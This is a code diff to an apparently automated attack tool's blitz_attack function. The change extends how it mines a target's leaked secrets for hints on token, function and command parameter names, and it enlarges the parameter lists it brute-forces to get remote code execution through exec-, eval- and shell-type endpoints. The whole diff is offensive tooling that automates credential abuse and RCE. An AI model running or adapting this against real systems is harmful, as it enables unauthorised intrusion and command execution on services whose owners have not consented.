@@ -394,15 +394,20 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
         if discovered_tokens:
             _status(f"Found {len(discovered_tokens)} tokens, testing RCE...", "93")
 
-        # Step 2: SMART token testing — parse hints from secrets to prioritize params
-        # Extract clues like "use key param with admin module"
+        # Step 2: SMART token testing — parse ALL hints from secrets
         hint_token_params = []
         hint_module_names = []
+        hint_cmd_params = []
         hint_headers = []
         for secret in result["secrets"]:
+            # Natural language hints
             hint_token_params.extend(re.findall(r'use\s+(\w+)\s+param', secret, re.IGNORECASE))
             hint_module_names.extend(re.findall(r'with\s+(\w+)\s+(?:module|action|endpoint)', secret, re.IGNORECASE))
             hint_headers.extend(re.findall(r'(?:Use|set)\s+(X-[\w-]+)\s+header', secret, re.IGNORECASE))
+            # JSON key hints — extract function names and param names from JSON
+            hint_module_names.extend(re.findall(r'"(?:privileged_fn|fn|function|endpoint|target_fn)"\s*:\s*"([^"]+)"', secret))
+            hint_cmd_params.extend(re.findall(r'"(?:task_param|cmd_param|param_name|input_param)"\s*:\s*"([^"]+)"', secret))
+            hint_token_params.extend(re.findall(r'"(?:auth_param|token_param|key_param)"\s*:\s*"([^"]+)"', secret))
 
         exec_acts = [(ep, ap, aw) for ep, ap, aw, _ in discovered_actions
                      if aw in ("run", "exec", "execute", "eval", "system", "shell", "cmd",
@@ -420,7 +425,10 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
             "auth", "key", "token", "api_key", "secret", "apikey",
             "credential", "pass", "code", "access", "session",
         ]))
-        cmd_params_test = ["cmd", "command", "c", "op", "exec", "q", "input"]
+        cmd_params_test = list(dict.fromkeys(hint_cmd_params + [
+            "task", "cmd", "command", "c", "op", "exec", "q", "input",
+            "job", "work", "payload", "data", "arg", "run", "do",
+        ]))
 
         for token in discovered_tokens:
             if exec_fn:
